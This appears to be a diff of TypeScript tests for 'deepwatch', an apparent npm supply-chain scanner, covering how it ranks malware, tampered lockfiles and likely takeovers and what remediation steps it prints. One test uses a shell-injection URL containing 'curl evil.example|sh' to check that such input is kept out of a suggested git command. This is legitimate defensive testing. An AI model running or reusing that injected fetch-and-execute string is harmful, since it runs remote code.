@@ -2,8 +2,10 @@ import assert from 'node:assert/strict';
 import { describe, it } from 'node:test';
 
 import { actionKind, planActions, shellQuote } from '../src/actions.ts';
+import { parseAllowlist } from '../src/allowlist.ts';
 import type { Report } from '../src/scan.ts';
 import type { Finding, RatedAdvisory } from '../src/score.ts';
+import { hijackOf, hijackScore, signal as make } from '../src/tiers.ts';
 import type { Signal } from '../src/types.ts';
 
 const advisory = (over: Partial<RatedAdvisory> = {}): RatedAdvisory => ({
@@ -30,15 +32,13 @@ const finding = (over: Partial<Finding> = {}): Finding => ({
   ...over,
 });
 
-const signal = (code: Signal['code'], points: number, extra: Partial<Signal> = {}): Signal => ({
-  code,
-  text: `${code} text`,
-  points,
-  ...extra,
-});
+const signal = (code: Signal['code'], extra: { url?: string } = {}): Signal => make(code, `${code} text`, extra);
 
 const withSignals = (signals: Signal[], over: Partial<Finding> = {}) =>
-  finding({ signals, hijackScore: Math.min(100, signals.reduce((s, x) => s + x.points, 0)), advisories: [], ...over });
+  {
+  const hijack = hijackOf(signals);
+  return finding({ signals, ...(hijack && { hijack }), hijackScore: hijackScore(signals), advisories: [], ...over });
+};
 
 const report = (findings: Finding[], lockfile = 'package-lock.json'): Report => ({
   tool: 'deepwatch',
@@ -55,7 +55,7 @@ const report = (findings: Finding[], lockfile = 'package-lock.json'): Report => 
 describe('the advice for malware', () => {
   it('states that machines are compromised only when an advisory says it is malware', () => {
     const steps = (f: Finding) => planActions(report([f]))[0]?.steps.join(' ') ?? '';
-    const removed = withSignals([signal('removed', 60)]);
+    const removed = withSignals([signal('removed')]);
     const known = { ...removed, malicious: true, advisories: [advisory({ malicious: true })] };
     assert.match(steps(known), /installed it is compromised: rotate/);
     // Still "do not install" and still a reason to rotate, but not a fact.
@@ -67,25 +67,30 @@ describe('the advice for malware', () => {
 describe('actionKind', () => {
   it('puts malware first: a malware advisory, or a version npm removed', () => {
     assert.equal(actionKind(finding({ malicious: true, kev: true })), 'malware');
-    assert.equal(actionKind(withSignals([signal('removed', 60)])), 'malware');
-    assert.equal(actionKind(withSignals([signal('never-published', 60)], { malicious: true })), 'malware');
+    assert.equal(actionKind(withSignals([signal('removed')])), 'malware');
+    assert.equal(actionKind(withSignals([signal('never-published')], { malicious: true })), 'malware');
   });
 
   it('then a lockfile URL that is not what it should be', () => {
-    assert.equal(actionKind(withSignals([signal('lockfile-url-mismatch', 60)], { kev: true })), 'tampered');
+    assert.equal(actionKind(withSignals([signal('lockfile-url-mismatch')], { kev: true })), 'tampered');
   });
 
   it('then a likely takeover, before a KEV vulnerability', () => {
-    const takeover = [signal('new-install-script', 40), signal('fresh', 20)];
+    const takeover = [signal('new-install-script'), signal('fresh')];
     assert.equal(actionKind(withSignals(takeover, { kev: true })), 'hijack');
-    assert.equal(actionKind(finding({ kev: true, signals: [signal('fresh', 20)], hijackScore: 20 })), 'kev');
+    assert.equal(actionKind(withSignals([signal('lockfile-no-integrity'), signal('obfuscated-code')])), 'hijack');
+    assert.equal(actionKind(finding({ kev: true, signals: [signal('fresh')], hijack: { level: 'review', because: ['fresh'] } })), 'kev');
   });
 
   it('then signals that only add up together, and then a vulnerability', () => {
     assert.equal(actionKind(finding()), 'advisory');
-    assert.equal(actionKind(finding({ signals: [signal('fresh', 20)], hijackScore: 20 })), 'advisory');
-    assert.equal(actionKind(withSignals([signal('new-install-script', 40)])), 'hijack');
-    assert.equal(actionKind(withSignals([signal('lockfile-http', 30), signal('lockfile-no-integrity', 20)])), 'tampered');
+    assert.equal(actionKind(finding({ signals: [signal('fresh')], hijack: { level: 'review', because: ['fresh'] } })), 'advisory');
+    assert.equal(actionKind(withSignals([signal('new-install-script')])), 'hijack');
+    assert.equal(actionKind(withSignals([signal('lockfile-http'), signal('lockfile-no-integrity')])), 'tampered');
+    assert.equal(actionKind(withSignals([signal('lockfile-http'), signal('typosquat')])), 'tampered');
+    assert.equal(actionKind(withSignals([signal('lockfile-http'), signal('obfuscated-code')])), 'hijack');
+    const [mixed] = planActions(report([withSignals([signal('lockfile-http'), signal('typosquat')])]));
+    assert.deepEqual(mixed?.why, ['lockfile-http text', 'typosquat text'], 'all that it took to fail');
   });
 });
 
@@ -95,7 +100,7 @@ describe('planActions', () => {
       report([
         finding({ name: 'vuln' }),
         finding({ name: 'ok', failing: false }),
-        withSignals([signal('lockfile-url-mismatch', 60)], { name: 'tampered' }),
+        withSignals([signal('lockfile-url-mismatch')], { name: 'tampered' }),
         finding({ name: 'evil', malicious: true, advisories: [advisory({ malicious: true })] }),
       ]),
     );
@@ -119,17 +124,17 @@ describe('planActions', () => {
 
   it('gives the git command that finds a lockfile change, quoting what came from outside', () => {
     const url = 'registry.npmjs.org/@evil/pkg/-/pkg-1.0.1.tgz';
-    const [a] = planActions(report([withSignals([signal('lockfile-url-mismatch', 60, { url })])], 'my app/package-lock.json'));
+    const [a] = planActions(report([withSignals([signal('lockfile-url-mismatch', { url })])], 'my app/package-lock.json'));
     assert.equal(a?.steps[1], `Find the change: git log -p -S ${url} -- 'my app/package-lock.json'`);
 
     // A URL a shell would read as more than a string is left out of the command.
     const nasty = "evil.example/x';curl evil.example|sh;'.tgz";
-    const [b] = planActions(report([withSignals([signal('lockfile-undeclared-url', 60, { url: nasty })])]));
+    const [b] = planActions(report([withSignals([signal('lockfile-undeclared-url', { url: nasty })])]));
     assert.equal(b?.steps[1], 'Find the change: git log -p -- package-lock.json');
   });
 
   it('suggests pinning the previous version and diffing against it for a likely takeover', () => {
-    const takeover = withSignals([signal('new-install-script', 40), signal('new-publisher', 25)], { previous: '1.0.0' });
+    const takeover = withSignals([signal('new-install-script'), signal('new-publisher')], { previous: '1.0.0' });
     const [a] = planActions(report([takeover]));
     assert.equal(a?.kind, 'hijack');
     assert.deepEqual(a?.steps, [
@@ -138,15 +143,37 @@ describe('planActions', () => {
       'Look into it: deepwatch inspect pkg@1.0.1',
       'If it turns out to be malicious and was installed with install scripts on, rotate the tokens and keys it could read.',
     ]);
-    const [b] = planActions(report([withSignals([signal('new-publisher', 25), signal('new-dependency', 25)])]));
+    const [b] = planActions(report([withSignals([signal('new-publisher'), signal('new-dependency')])]));
     assert.deepEqual(b?.steps, [
       'Hold it back to the version before it until it is checked.',
       'Look into it: deepwatch inspect pkg@1.0.1',
     ]);
   });
 
+  it('says what is known about lost provenance, and how to accept the risk', () => {
+    const [a] = planActions(report([withSignals([signal('fresh'), signal('provenance-dropped')], { previous: '1.0.0' })]));
+    const entry = '{"package":"pkg@1.0.1","ids":["provenance-dropped"],"reason":"","expires":"2026-12-28"}';
+    assert.equal(a?.kind, 'hijack');
+    assert.deepEqual(a?.why.slice(2), [
+      'What is known: CI built and published 1.0.0 with provenance, and this version has none.',
+      'What is not: a maintainer may have published it by hand, or somebody has a stolen token. The registry does not tell which.',
+    ]);
+    assert.match(a?.steps[0] ?? '', /^Wait: it no longer blocks once the release is older than the cooldown/);
+    assert.equal(a?.steps[1], 'See what changed: npm diff --diff=pkg@1.0.0 --diff=pkg@1.0.1');
+    assert.ok(a?.steps[3]?.endsWith(`with your reason: ${entry}`));
+    assert.ok(a?.commands.includes(entry), 'on a line of its own');
+    // As it is the entry is refused: somebody has to write the reason.
+    assert.throws(() => parseAllowlist(`{"allow":[${entry}]}`, 'a.json'), /"reason" must say why/);
+    assert.equal(parseAllowlist(`{"allow":[${entry.replace('"reason":""', '"reason":"asked"')}]}`, 'a.json').length, 1);
+
+    const [stays] = planActions(report([withSignals([signal('fresh'), signal('provenance-dropped'), signal('new-dependency')], { previous: '1.0.0' })]));
+    assert.match(stays?.steps[0] ?? '', /^Wait until the release is older/, 'waiting alone does not clear it');
+    const [more] = planActions(report([withSignals([signal('fresh'), signal('provenance-dropped'), signal('new-install-script')], { previous: '1.0.0' })]));
+    assert.equal(more?.allowEntry, undefined, 'accepting it would not be enough');
+  });
+
   it('says to check the name and version npm never had, not to rotate tokens', () => {
-    const missing = withSignals([signal('never-published', 60), signal('typosquat', 25)], { introducedBy: ['pkg@1.0.1'] });
+    const missing = withSignals([signal('never-published'), signal('typosquat')], { introducedBy: ['pkg@1.0.1'] });
     const [a] = planActions(report([missing]));
     assert.equal(a?.kind, 'missing');
     assert.deepEqual(a?.steps, [
